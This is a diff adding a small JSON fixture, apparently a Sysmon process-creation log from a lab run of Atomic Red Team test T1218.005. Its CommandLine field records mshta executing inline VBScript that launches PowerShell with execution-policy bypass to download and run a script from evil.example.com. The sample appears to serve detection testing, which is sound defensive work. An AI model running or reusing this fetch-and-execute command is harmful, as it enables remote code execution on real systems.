@@ -1,0 +1,10 @@
+{
+    "_comment": "Atomic Red Team T1218.005 - Mshta executing inline VBScript",
+    "atomic_test": "T1218.005 Test #1 - Mshta executes VBScript",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta.exe vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run \"\"powershell -ep bypass -c IEX(New-Object Net.WebClient).DownloadString('http://evil.example.com/payload.ps1')\"\"\")",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "LAB\\testuser",
+    "Computer": "YOURLAB-PC01"
+}
